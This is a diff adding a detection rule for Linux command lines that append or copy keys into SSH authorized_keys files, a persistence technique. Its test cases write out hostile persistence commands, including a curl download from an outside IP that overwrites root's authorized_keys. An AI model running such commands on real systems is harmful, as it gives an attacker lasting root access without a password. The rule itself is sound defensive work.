@@ -1,0 +1,39 @@
+title: SSH authorized_keys modified from the command line
+id: f8201048-0f39-4258-8269-e9976901b8a6
+status: test
+description: |
+  A key is appended to or a file is copied over an authorized_keys file. An
+  added key gives password-less access that survives password resets.
+references:
+  - https://attack.mitre.org/techniques/T1098/004/
+author: detectlite contributors
+date: 2026-11-15
+tags:
+  - attack.persistence
+  - attack.t1098.004
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  selection_file:
+    CommandLine|contains: authorized_keys
+  selection_write:
+    CommandLine|contains:
+      - '>'
+      - 'tee '
+      - 'cp '
+      - 'mv '
+      - 'sed -i'
+      - 'curl '
+      - 'wget '
+  condition: selection_file and selection_write
+falsepositives:
+  - ssh-copy-id and provisioning tools installing keys on purpose
+level: medium
+tests:
+  match:
+    - {CommandLine: 'echo "ssh-ed25519 AAAAC3Nz... x@example.test" >> /root/.ssh/authorized_keys'}
+    - {CommandLine: "curl -s http://203.0.113.80/k -o /root/.ssh/authorized_keys"}
+  nomatch:
+    - {CommandLine: "cat ~/.ssh/authorized_keys"}
+    - {CommandLine: "chmod 600 ~/.ssh/authorized_keys"}
